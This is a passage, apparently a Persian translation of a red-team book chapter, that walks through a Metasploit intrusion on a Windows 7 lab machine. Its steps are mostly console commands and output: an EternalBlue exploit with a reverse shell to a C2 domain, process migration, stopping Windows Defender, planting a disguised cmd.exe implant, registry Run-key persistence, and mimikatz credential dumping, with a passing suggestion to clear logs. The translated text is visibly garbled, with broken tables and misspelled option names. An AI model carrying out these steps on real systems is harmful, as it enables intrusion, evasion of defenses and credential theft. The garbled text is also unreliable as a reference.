+<p>پس از تعیین payLoap، LHOSsT را روی etho (آدرس IP عمومی خود) و Lrort را روی 80 تنظیم می‌کنید، زیرا اپراتور شما تأیید کرده است که پورت 443 محدود است. اگرچه می‌توانید از یک بار HTTPS برای شبیه‌تر کردن ترافیک بیشتر به ترافیک وب استفاده کنید، این بار ساده TCP معکوس کافی است زیرا بارهای Meterpreter قبلاً رمزگذاری شده‌اند. در نهایت، exitonSsession را روی false تنظیم می‌کنید تا شنونده شما حتی پس از برقراری ارتباط موفق فعال بماند، که به شما امکان می‌دهد بدون راه‌اندازی مجدد کار شنونده، به دنبال پوسته‌ها باشید. کنترل کننده اکسپلویت را به صورت زیر شروع کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">msf6 exploit(multi/handler) &gt;
+
+[*] Exploit running as background job 0.
+
+[*] Exploit completed, but no session was created.
+[+] Started reverse TCP handler on 172.31.19.92:80</code></pre></div>
+<p>می‌توانستید به‌جای آن، آدرس IP را برای Lost به صورت دستی مشخص کنید، اما به یاد داشته باشید، در یک تعامل در دنیای واقعی، می‌خواهید تا حد امکان اسکریپت بنویسید. علاوه بر این، etho برای اتوماسیون بهتر است زیرا حتی اگر آدرس IP بین استقرار سرور تغییر کند، کار می کند.</p>
+<h2 id="sec-6">بهره برداری از هدف</h2>
+<p>اپراتور شما اکنون می تواند با پیکربندی بار برای اتصال به سرور C2 شما، با خیال راحت از هدف خود سوء استفاده کند. برای سناریوهای این کتاب، به جای تنظیم دستی آدرس IP عمومی، نام دامنه test-c2.injection.sh را پیکربندی کرده‌ام. هر یک از این گزینه‌ها کار می‌کند، اما استفاده از نام دامنه انعطاف‌پذیرتر است زیرا می‌توانید آن را به سرورهای مختلف C2 بدون تغییر پیکربندی بار خود هدایت کنید، در حالی که آدرس IP ممکن است با چرخش سرورهای جدید برای فرار تغییر کند. این رویکرد همچنین در این سناریوی خاص کمک می کند، زیرا اپراتور در حال اجرا خواهد بود</p>
+<p>اکسپلویتی که در نهایت نیاز به فراخوانی یک سیستم راه دور متفاوت دارد (هندلر مبتنی بر ابر Metasploit که شما مستقر کرده‌اید). اکسپلویت را به صورت زیر اجرا کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">msf6 exploit(multi/handler) &gt;
+msf6 exploit(windows/smb/ms17_010_eternalblue) &gt;
+msf6 exploit(windows/smb/ms17_010_eternalblue) &gt;
+msf6 exploit(windows/smb/ms17_010_eternalblue) &gt;
+msf6 exploit(windows/smb/ms17_010_eternalblue) &gt;
+
+Module options (exploit/windows/smb/ms17_010_eternalblue):</code></pre></div>
+<p>نام تنظیم فعلی توضیحات مورد نیاز</p>
+<p>RHOSTS 192.168.2.104 بله میزبان(های) هدف، شناسه محدوده CIDR،</p>
+<p>یا فایل میزبان با نحو "file:&lt;path&gt;" RPORT 445 بله پورت هدف (TCP) SMBDomain * خیر (اختیاری) دامنه ویندوز برای استفاده</p>
+<p>احراز هویت SMBPass نه خیر (اختیاری) رمز عبور برای</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">specified username
+
+as
+
+exploit Target.
+
+Target.
+
+Payload options (windows/x64/meterpreter/reverse_tcp):</code></pre></div>
+<p>نام تنظیم فعلی توضیحات مورد نیاز</p>
+<p>EXITFUNC thread بله تکنیک خروج (پذیرفته شده: '', seh, thread,</p>
+<p>فرآیند، هیچکدام) LHOST test-c2.injection.sh بله آدرس Listen (ممکن است یک رابط مشخص شود) LPORT 80 بله پورت Listen</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">Exploit target:</code></pre></div>
+<p>نام شناسه</p>
+<p>0 Windows 7 و Server 2008 R2 (x64) ALL Service Pack</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">They launch the exploit, and you get a shell. Step one of "gain access" has been
+achieved.
+msf6 exploit(windows/smb/ms17_010_eternalblue) &gt;
+
+[-] Handler failed to bind to 3.21.114.20:80: --
+[*] Started reverse TCP handler on 0.0.0.0:80
+[*] 192.168.2.104:445 - Using auxiliary/scanner/smb/smb_ms17_010 as check
+...
+msf6 exploit(multi/handler) &gt;
+[*] Sending stage (206403 bytes) to 75.62.72.13</code></pre></div>
+<p>بازگشت به سرور C2، باید یک جلسه جدید باز شود:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">[*] Meterpreter session 2 opened (172.31.19.92:80 -&gt; 75.62.72.13:58495) at
+    2025-04-18 21:36:27 +0000</code></pre></div>
+<p>توجه داشته باشید که اگرچه هندلر در ابتدا به IP داخلی شما (172.31.19.92) متصل می شود، پس از اجرای اکسپلویت به 0.0.0.0 متصل می شود تا اتصالات را از هر رابطی بپذیرد.</p>
+<h2 id="sec-7">حفظ دسترسی: ایجاد پایداری با Metasploit</h2>
+<p>اکسپلویت MS17-010 می تواند کمی ناپایدار باشد، بنابراین برای حفظ دسترسی باید سریعاً با انتقال پوسته خود اقدام کنید. در یک عملیات دنیای واقعی، از گزینه prepend migrate برای انجام خودکار این کار بلافاصله پس از اجرا استفاده می‌کردید، اما در اینجا این کار را به صورت دستی انجام خواهید داد. برای انجام این کار، شما به سادگی فرآیند هدف دیگری را که به عنوان سیستم NT/Authority در حال اجراست شناسایی کنید و با دستور migrate به آن فرآیند تزریق کنید. اگر به فرآیندهای در حال اجرا نگاه کنید، P1D 1364 (فرایند svchost.exe در سطح سیستم) هدف خوبی به نظر می رسد، زیرا احتمال خاتمه یافتن یک فرآیند خدماتی نسبت به فرآیند کاربر کمتر است. پوسته خود را به روش زیر به آن فرآیند مهاجرت کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">meterpreter &gt;
+...</code></pre></div>
+<p>8 NT AUTHORITY\SYSTEM 592 472 svchost.exe x64 668 472 svchost.exe x64 8 NT AUTHORITY\SERVICE شبکه 760 472 svchost.exe x64 8 NT AUTHORITY Svq1qxv x64 x64 © NT AUTHORITY\SYSTEM 824 472 svchost.exe x64 © NT AUTHORITY\SYSTEM 944 472 svchost.exe x64 NT AUTHORITY\SYSTEM 1028 472 svchost.exe svchost.exe svchost.exe 1164 472 svchost.exe x64 © NT AUTHORITY\SYSTEM 1200 472 svchost.exe x64 NT AUTHORITY\LOCAL SERVICE 1364 472 svchost.exe x64 © NT AUTHORITY\SYST</p>
+<p>C: \Windows\system32\svchost.exe 1548 472 spoolsv.exe x64 © NT AUTHORITY\SYSTEM</p>
+<p>C: \Windows\System32\spoolsv.exe 1580 472 wmpnetwk.exe x64 NT AUTHORITY\NETWORK SERVICE 1604 472 taskhost.exe x64 1 Biggie-PC\Biggie</p>
+<p>C: \Windows\system32\taskhost.exe 1692 472 svchost.exe x64 © NT AUTHORITY\SYSTEM 1800 472 svchost.exe x64 NT AUTHORITY\NETWORK SERVICE 2088 8088 3q1xvxv x64</p>
+<p>C: \Windows\system32\Dwm.exe 2152 2068 explorer.exe x64 1 Biggie-PC\Biggie</p>
+<p>C: \Windows\system32\inetsrv\w3wp.exe 2644 412 LogonUI.exe x64 1 NT AUTHORITY\SYSTEM</p>
+<p>C: \Windows\system32\LogonUI.exe 2880 472 sppsvc.exe x64 NT AUTHORITY\NETWORK SERVICE</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">meterpreter &gt;
+[*] Migrating from 1548 to 1364...
+[+] Migration completed successfully.</code></pre></div>
+<p>با تثبیت پوسته، می توانید روی حفظ دسترسی تمرکز کنید. اپراتور شما در محل خواهد ماند تا زمانی که بتوانید پایداری خود را تأیید کنید</p>
+<p>کار می کنند و پس از آن می توانند با خیال راحت و با اطمینان به سمت اهداف جدید حرکت کنند.</p>
+<p>با پیروی از این اصل که "یک پوسته هیچ است و دو پوسته یکی است"، اکنون دو جلسه اضافی برای افزونگی ایجاد خواهید کرد. با این حال، در اینجا باید مراقب باشید: اگرچه پوسته Meterpreter با موفقیت در حافظه اجرا می شود، این مرحله بعدی نیاز به نوشتن ایمپلنت های جدید روی دیسک دارد. اگرچه فهرست فرآیندها هیچ فرآیند دفاعی آشکاری را نشان نمی‌دهد و هر EDR موجود ضعیف به نظر می‌رسد، اما همچنان باید با احتیاط ادامه دهید. EDR ضعیف ممکن است هنوز هم ایمپلنت های مبتنی بر دیسک را شناسایی کند، حتی اگر اکسپلویت در سطح هسته شما در ابتدا آن را دور زده باشد.</p>
+<h2 id="sec-8">غیرفعال کردن Windows Defender</h2>
+<p>اگر وارد یک پوسته فرمان شوید، می توانید به صورت دستی بررسی کنید که آیا Windows Defender (یا Microsoft Defender) فعال است، حتی اگر در لیست فرآیند مشخص نباشد:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">meterpreter &gt;
+Process 3692 created.
+Channel 1 created.
+Microsoft Windows [Version 6.1.7601]
+Copyright (c) 2009 Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32 &gt;
+sc query windefend
+
+SERVICE_NAME: windefend</code></pre></div>
+<p>نوع: 26 WIN32_SHARE_PROCESS STATE: 4 RUNNING (STOPPABLE، NOT_PAUSABLE، ACCEPTS_ SHUTDOWN) WIN32_EXIT_CODE: @ (0x0) SERVICE_EXIT_CODE: 0 (xvTv2CK) WAIT_HINT: 0x0</p>
+<ul><li><span class="li-text">در این حالت، به نظر می رسد که Windows Defender فعال است. خوب است</span></li></ul>
+<p>چیزی که بررسی کردید، زیرا حتی نسخه های قدیمی Windows Defender</p>
+<p>اغلب می تواند بارهای مترپرتر را روی دیسک تشخیص دهد!</p>
+<p>با این حال، شما به دور از گیر افتادن هستید. از آنجایی که در این سیستم از امتیازات مدیر برخوردار هستید، می توانید به سادگی Windows Defender را غیرفعال کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">C:\Windows\system32 &gt;
+sc stop windefend
+
+SERVICE_NAME: windefend</code></pre></div>
+<p>نوع: 20 WIN32_SHARE_PROCESS STATE: 4 RUNNING (STOPPABLE، NOT_PAUSABLE، ACCEPTS_ SHUTDOWN) WIN32_EXIT_CODE: @ (0x0) SERVICE_EXIT_CODE: 0 (xvTv2CK) WAIT_HINT: 0x0</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">C:\Windows\system32&gt;
+sc query windefend
+
+SERVICE_NAME: windefend</code></pre></div>
+<p>TYPE: 20 WIN32_SHARE_PROCESS STATE: 1 STOPPED WIN32_EXIT_CODE: @ (0x0) SERVICE_EXIT_CODE: 0 (0x0) نقطه بازرسی: 0x0 ⧬⧟3 WAIT_HINT</p>
+<h2 id="sec-9">تولید بار متری</h2>
+<p>همانطور که قبلا ذکر شد، به نظر نمی رسد هدف به طور منظم سیستم های خود را وصله می کند، و همچنین هیچ ابزار امنیتی اضافی ندارد. در بهترین حالت، گزارش‌های محلی روی سیستم دارد، اما می‌توانید به راحتی آن‌ها را پاک کنید تا ردیابی‌های خود را پوشش دهید. با این حال، شما باید مراقب باشید. پس از غیرفعال کردن Windows Defender، نمی‌توانید virus.exe را روی هدف خود بیاندازید و آن را یک برد بنامید. در عوض، باید مکان‌های نامحسوس و نام‌های پردازشی را انتخاب کنید که با فعالیت عادی سیستم ترکیب می‌شوند.</p>
+<p>از آنجایی که cmd.exe یک باینری رایج سیستم ویندوز است، شما از آن نام برای یک باینری ایمپلنت استفاده خواهید کرد که به سرور C2 شما اشاره می کند، همان روشی که بار بهره برداری شما انجام داد. جلسه Meterpreter خود را پس‌زمینه قرار دهید و اکسپلویت را به صورت زیر ایجاد کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">msf6 payload(windows/x64/meterpreter/reverse_tcp) &gt;
+
+Module options (payload/windows/x64/meterpreter/reverse_tcp):</code></pre></div>
+<p>نام تنظیم فعلی توضیحات مورد نیاز</p>
+<p>فرآیند EXITFUNC بله تکنیک خروج (پذیرفته شده: '', seh, thread,</p>
+<p>فرآیند، هیچکدام) LHOST بله آدرس Listen (ممکن است یک رابط مشخص شود) LPORT 4444 بله پورت Listen</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">msf6 payload(windows/x64/meterpreter/reverse_tcp) &gt;
+
+LHOST =&gt; test-c2.injection.sh
+
+msf6 payload(windows/x64/meterpreter/reverse_tcp) &gt;
+LPORT =&gt; 80
+
+msf6 payload(windows/x64/meterpreter/reverse_tcp) &gt;
+[*] Writing 7168 bytes to cmd.exe...</code></pre></div>
+<p>سپس، مجدداً به جلسه Meterpreter خود متصل شوید و به دایرکتوری C:\Windows\ بروید. می‌خواهید مطمئن شوید که باینری خود را در فهرستی که حاوی cmd.exe واقعی نیست، ذخیره کنید. اگرچه این یک راه هوشمندانه برای بازگرداندن پوسته هر بار که کسی سعی می‌کند Command Prompt را اجرا کند، می‌تواند باعث شک شود اگر Command Prompt به طور ناگهانی از کار بیفتد. در جلسه فعلی خود، باینری ایمپلنت جدید خود را آپلود کنید و آن را دو بار اجرا کنید تا دو پوسته اضافی شما ایجاد شود:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">meterpreter &gt;
+[*] uploading : cmd.exe -&gt; cmd.exe
+[*] Uploaded 7.00 KiB of 7.00 KiB (100.0%): cmd.exe -&gt; cmd.exe
+[*] uploaded : cmd.exe -&gt; cmd.exe
+meterpreter &gt;
+Process 1788 created.
+Channel 3 created.
+Microsoft Windows [Version 6.1.7601]
+Copyright (c) 2009 Microsoft Corporation. All rights reserved.
+
+C:\Windows&gt;
+.\cmd.exe
+
+C:\Windows&gt;
+
+[*] Sending stage (206403 bytes) to 75.62.72.13
+[*] Meterpreter session 2 opened (172.31.19.92:80 -&gt; 75.62.72.13:58354) at
+2025-04-18 23:21:50 +0000
+
+C:\Windows&gt;
+.\cmd.exe
+
+C:\Windows&gt;[*] Sending stage (206403 bytes) to 75.62.72.13
+[*] Meterpreter session 3 opened (172.31.19.92:80 -&gt; 75.62.72.13:58355) at
+2025-04-18 23:21:54 +0000
+
+msf6 payload(windows/x64/meterpreter/reverse_tcp) &gt;
+
+Active sessions
+================</code></pre></div>
+<p>شناسه نام نوع اتصال اطلاعات</p>
+<p>1 مترپرتر x64/ویندوز NT AUTHORITY\SYSTEM @ BIGGIE-PC 172.31.19.92:80 -&gt;</p>
+<p>75.62.72.13:58351 (192.168.2.104) 2 متری x64/ویندوز NT AUTHORITY\SYSTEM @ BIGGIE-PC 172.31.19.92:80 -&gt;</p>
+<p>75.62.72.13:58354 (192.168.2.104) 3 متری x64/ویندوز NT AUTHORITY\SYSTEM @ BIGGIE-PC 172.31.19.92:80 -&gt;</p>
+<p>75.62.72.13:58355</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">(192.168.2.104)</code></pre></div>
+<p>اکنون که چندین جلسه ایجاد کرده اید، حداقل الزامات افزونگی را برآورده کرده اید و می توانید در صورت آفلاین شدن سیستم، مقداری پایداری واقعی را به عنوان بیمه تنظیم کنید.</p>
+<h2 id="sec-10">پیکربندی گزینه های ماندگاری</h2>
+<p>یک بار دیگر به msfconsole برگردید و Search persistence را تایپ کنید تا گزینه های ماندگاری خود را مشاهده کنید. گزینه های زیادی برای چندین پلتفرم به شما ارائه می شود:</p>
+<p>35 post/windows/manage/persistence_exe ormal بدون Windows Manage Persistent EXE Payload Installer</p>
+<p>36 exploit/windows/local/s4u_persistence 2013-01-02 عالی بدون Windows Manage User Level Persistent Payload Installer</p>
+<p>37 exploit/windows/local/persistence 2011-10- 19 عالی بدون Windows Persistent Registry Startup Payload Installer</p>
+<p>38 اکسپلویت/ویندوز/محلی/persistence_service 2018-10- 20 عالی بدون نصب کننده Windows Persistent Service</p>
+<p>39 exploit/windows/local/registry_persistence 2015-07- 01 عالی بله فقط رجیستری ویندوز ماندگاری</p>
+<p>40 exploit/windows/local/persistence_image_exec_options 2008 -06- 28 عالی بدون ویندوز فرآیند خاموش ماندگاری خروج</p>
+<p>41 exploit/linux/local/yum_package_manager_persistence 2003-12- 17 عالی No Yum Package Manager Persistence</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">rc.local Persistence
+Interact with a module by name or index. For example info 44, use 44 or use
+exploit/linux
+/local/motd_persistence
+msf6 &gt;</code></pre></div>
+<p>ماژول windows/local/persistence_service عموماً یک انتخاب محکم است، زیرا یک وظیفه سرویس ویندوز نسبتاً قابل اعتماد ایجاد می کند که به غیر از ورودی های گزارش مربوط به ایجاد و اجرای سرویس، به خوبی پنهان است. Io مکانیسم پایداری را ساده نگه می دارد، اما به جای آن از ماژول windows/local/persistence استفاده می کند که یک کلید رجیستری برای اجرای ایمپلنت شما در یک فهرست خاص در هنگام راه اندازی سیستم ایجاد می کند:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">msf6 payload(windows/x64/meterpreter/reverse_tcp) &gt;
+msf6 exploit(windows/local/persistence) &gt;
+
+Module options (exploit/windows/local/persistence):</code></pre></div>
+<p>نام تنظیم فعلی توضیحات مورد نیاز</p>
+<p>تأخیر 10 بله تأخیر (در چند ثانیه) برای بار ثابت به</p>
+<p>به اتصال مجدد ادامه دهید EXE_NAME نه نه نام فایل برای باری که باید در آن استفاده شود</p>
+<p>میزبان هدف (% RAND%.exe به طور پیش فرض). PATH هیچ مسیری برای نوشتن محموله (%TEMP% به طور پیش فرض). REG_NAME نه نه نامی که باید مقدار رجیستری را برای ماندگاری فراخوانی کرد</p>
+<p>در میزبان هدف (% RAND% به طور پیش فرض). SESSION بله بله جلسه ای که این ماژول در آن اجرا می شود. کاربر راه‌انداز بله نوع راه‌اندازی برای بار ثابت.</p>
+<p>(پذیرفته شده: USER، SYSTEM) نام فایل مورد استفاده برای VBS پایدار VBS_NAME بدون اسکریپت در میزبان هدف (%RAND% توسط</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">default).
+
+Exploit target:</code></pre></div>
+<p>نام شناسه</p>
+<ul><li><span class="li-text">ویندوز</span></li></ul>
+<p>این ماژول در حالی که بیشتر قابل تشخیص است، بسیار قابل تنظیم است. گزینه های اصلی که برای این بار پیکربندی می کنید ExE_NAME، PATH، STARTUP و SESSION هستند:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">msf6 exploit(windows/local/persistence) &gt;
+msf6 exploit(windows/local/persistence) &gt;
+msf6 exploit(windows/local/persistence) &gt;
+msf6 exploit(windows/local/persistence) &gt;
+msf6 exploit(windows/local/persistence) &gt;
+
+Module options (exploit/windows/local/persistence):</code></pre></div>
+<p>نام تنظیم فعلی توضیحات مورد نیاز</p>
+<p>تأخیر (بر حسب ثانیه) برای بار ثابت DELAY 10 تا</p>
+<p>به اتصال مجدد ادامه دهید EXE_NAME svchost.exe نام فایل برای باری که در هیچ موردی استفاده نمی‌شود</p>
+<p>میزبان هدف (% RAND%.exe به طور پیش فرض). PATH C:\Windows Path برای نوشتن payload (%TEMP% به طور پیش فرض). نام برای فراخوانی مقدار رجیستری برای REG_NAME بدون ماندگاری</p>
+<p>در میزبان هدف (% RAND% به طور پیش فرض). جلسه ای که این ماژول در آن اجرا می شود. جلسه 1 بله نوع راه اندازی برای بار ثابت. راه‌اندازی سیستم بله (پذیرفته شده: USER، SYSTEM) نام فایل مورد استفاده برای VBS دائمی VBS_NAME بدون اسکریپت در میزبان هدف (به طور پیش‌فرض %RAND%).</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">Payload options (windows/x64/meterpreter/reverse_tcp):</code></pre></div>
+<p>نام تنظیم فعلی توضیحات مورد نیاز</p>
+<p>فرآیند EXITFUNC بله تکنیک خروج (پذیرفته شده: '', seh,</p>
+<p>رشته، فرآیند، هیچکدام) LHOST test-c2.injection.sh بله آدرس Listen (یک رابط ممکن است</p>
+<p>مشخص شده) LPORT 80 بله پورت Listen</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">**DisablePayloadHandler: True (RHOST and RPORT settings will be ignored!)**
+
+Exploit target:</code></pre></div>
+<p>نام شناسه</p>
+<ul><li><span class="li-text">ویندوز</span></li></ul>
+<p>سایر گزینه‌ها روی مقادیر تصادفی تنظیم شده‌اند، اگرچه در دنیای واقعی، عملیات تیم قرمز می‌خواهد آنها را به صراحت تنظیم کند تا پیکربندی و پاکسازی شما را راحت‌تر دنبال کند. در حالی که بسیاری از ماژول‌های Metasploit، از جمله این یکی، ویژگی‌های پاکسازی خودکار و خروجی دقیق نام‌های تولید شده را ارائه می‌دهند، برخی از ماژول‌های ارسال‌شده توسط جامعه فاقد این قابلیت‌ها هستند. همیشه قبل از استفاده از یک ماژول، ویژگی های پاکسازی آن را بررسی کنید تا در صورت نیاز بتوانید برای حذف مصنوع برنامه ریزی کنید.</p>
+<p>پس از پیکربندی تنظیمات، باید payLoap را تنظیم کنید که Metasploit از آن برای تولید ایمپلنت دائمی شما استفاده می‌کند و یک باینری به نام svchost.exe ایجاد کرده و آن را در C:\Windows\ ذخیره می‌کند. تنظیمات این ایمپلنت دقیقاً مشابه cmd.exe است.</p>
+<h2 id="sec-11">با استفاده از Metasploit Cleanup Automation Resource</h2>
+<p>اکنون می توانید این اسکریپت را اجرا کرده و پایداری را ایجاد کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">msf6 exploit(windows/local/persistence) &gt;
+
+[*] Running persistent module against BIGGIE-PC via session ID: 1
+[+] Persistent VBS script written on BIGGIE-PC to C:\Windows\zJLhsa.vbs
+
+[*] Installing as HKLM\Software\Microsoft\Windows\CurrentVersion\Run\JUZGMJUL
+
+[+] Installed autorun on BIGGIE-PC as
+HKLM\Software\Microsoft\Windows\CurrentVersion
+    \Run\JUZGMJUL
+
+[*] Clean up Meterpreter RC file: /root/.msf4/logs/persistence/BIGGIE-
+    PC_20200418.2833/BIGGIE-PC_20200418.2833.rc</code></pre></div>
+<p>شما خروجی دوستانه ای را که انتظار دارید به همراه یک اسکریپت منبع Metasploit دریافت می کنید که می تواند در صورت نیاز پاکسازی را برای شما به صورت خودکار انجام دهد.</p>
+<p>پاکسازی بخش مهمی از هر عملیات امنیتی تهاجمی است. اگر تیم دفاعی مشتری شما بتواند شما را بگیرد، اعضای تیم نیز ممکن است بتوانند به تنهایی از پس پاکسازی برآیند. با این حال، حتی اگر آنها شما را بگیرند، روند شما را بکشند، و باینری را حذف کنند، ممکن است مصنوعات دائمی مانند ورودی های رجیستری مخرب را نادیده بگیرند.</p>
+<p>اگر بعد از رسیدن به هدفتان همچنان دسترسی دارید، به محض اینکه کارتان تمام شد پاکسازی کنید. تسترهای نفوذ باید در حین حرکت تمیز کنند، اما تیم‌های قرمز نیاز به ارزیابی‌های مداوم و طولانی‌تری دارند، بنابراین فرآیندهای پاکسازی آنها متفاوت است. در صورت از دست دادن دسترسی در حین ارزیابی، حفظ یادداشت های دقیق بسیار مهم است.</p>
+<p>هنگامی که درگیری به پایان رسید و دیگر دسترسی ندارید، باید از نزدیک با تیم های مدافع کار کنید تا آنها بتوانند آثاری را که به جا گذاشته اید شناسایی و پاکسازی کنند. این بخشی از بهداشت خوب تیم قرمز است. حفظ مستندات دقیق و پروتکل‌های پاکسازی فقط مربوط به پوشش مسیرهای شما نیست. این در مورد ارائه ارزش برای مشتری با آشکار کردن آسیب پذیری های بالقوه نادیده گرفته شده در زیرساخت های دفاعی آنها است.</p>
+<h2 id="sec-12">اقدام بر اساس هدف: استخراج اعتبار با</h2>
+<p>میمیکاتز</p>
+<p>با اجرای موفقیت آمیز بار پایداری شما، اپراتور شما می تواند به کار بعدی خود ادامه دهد و شما می توانید به هدف ادامه دهید: برداشت اعتبار. از آنجایی که به صورت سیستمی اجرا می‌کنید، Windows Defender را غیرفعال کرده‌اید، و یک جلسه Meterpreter باز دارید، دستیابی به هدف به سادگی اجرای دو دستور است.</p>
+<p>اولین مورد کیوی بار است. دوباره با یکی از جلسات Meterpreter خود تعامل کنید و موارد زیر را انجام دهید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">meterpreter &gt;
+Loading extension kiwi...</code></pre></div>
+<p>= mimikatz 2.2.0 20191125 (x64/Windows) HH ##. "A La Vie, A L'Amour" - (oc.eo) HH / \ ## /*** Benjamin DELPY 'gentilkiwi' (benjamin@gentilkiwi.com)</p>
+<p>'HH v ##' Vincent LE TOUX (vincent. lLetoux@gmail.com) HEHE | &gt; http://pingcastle.com / http://mysmartlogon.com ***/موفقیت.</p>
+<ul><li><span class="li-text">این یک نسخه سازگار با ویندوز 7 و نسخه های بعدی x64 بیتی را بارگیری می کند</span></li></ul>
+<p>Mimikatz که می توانید درست در زمینه پوسته Meterpreter خود استفاده کنید (کیوی نام پسوند Meterpreter برای نسخه مدرن Mimikatz است). استفاده از بارگذاری mimikatz نیز کار می کند، اما از نظر ویژگی ها عقب مانده است و معمولاً برای سیستم های 32 بیتی و نسخه های قدیمی تر ویندوز محفوظ است.</p>
+<p>دستور دوم creds_alt است:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">meterpreter &gt;
+...
+Kiwi Commands
+==============</code></pre></div>
+<p>توضیحات فرمان</p>
+<p>creds all بازیابی همه اعتبارنامه ها (تجزیه شده) creds_kerberos بازیابی کربروس creds (تجزیه شده) creds_msv بازیابی اعتبارات LM/NTLM (تجزیه شده) creds_ssp بازیابی اعتبارات SSP creds_tspkg بازیابی اعتبارات TsPkg (تجزیه شده)</p>
+<p>بازیابی اعتبار WDigest (تجزیه شده) creds_wdigest dcsync بازیابی اطلاعات حساب کاربری از طریق DCSync (تجزیه نشده) dcsync_ntLm بازیابی حساب کاربری NTLM هش، SID و RID از طریق DCSync golden_ticket_create ایجاد یک لیست طلایی kerberos kerberos_ticket_purge پاک کردن هر بلیط kerberos در حال استفاده kerberos_ticket_use استفاده از بلیط kerberos kiwi_cmd اجرای یک دستور mimikatz دلخواه (تجزیه نشده) Llsa_dump_sam Dump LSA SAM (تجزیه نشده) lsa_dump_secrets lsa_dump_secrets حذف اسرار کاربر LSA Chash (unpar)</p>
+<p>نمایه‌ها/اعتبارهای وای‌فای را برای کاربر فعلی wifi_List فهرست کنید</p>
+<p>فهرست نمایه‌ها/اعتبارهای وای‌فای مشترک (نیاز به SYSTEM) wifi_List_shared meterpreter &gt; creds_all</p>
+<ul><li><span class="li-text">می توانید دقیقاً با استفاده از Mimikatz چه چیزی را استخراج کنید</span></li></ul>
+<p>البته گزینه‌های موجود دیگر، اما creds_all «همه اعتبارنامه‌ها» را در اختیار شما قرار می‌دهد که از طریق سرویس زیرسیستم مرجع امنیت محلی (LSASS)، اسرار مقامات امنیتی محلی (LSA) و هش‌های مدیریت حساب‌های امنیتی (SAM) قابل دستیابی هستند.</p>
+<p>البته، خروجی دقیق شما بسته به سیستمی که برای این تمرین هدف قرار می دهید متفاوت خواهد بود، اما اگر از چیزی مانند Metasploitable 3 استفاده می کنید، مطمئناً یک رمز عبور واضح به دست خواهید آورد:</p>
+<p>نام کاربری رمز عبور دامنه (تهی) (تهی) (تهی)</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">--------------------------------------
+TSPKG Credentials
+--------------------------------------</code></pre></div>
+<p>نام کاربری رمز عبور دامنه</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">--------------------------------------
+Kerberos Credentials
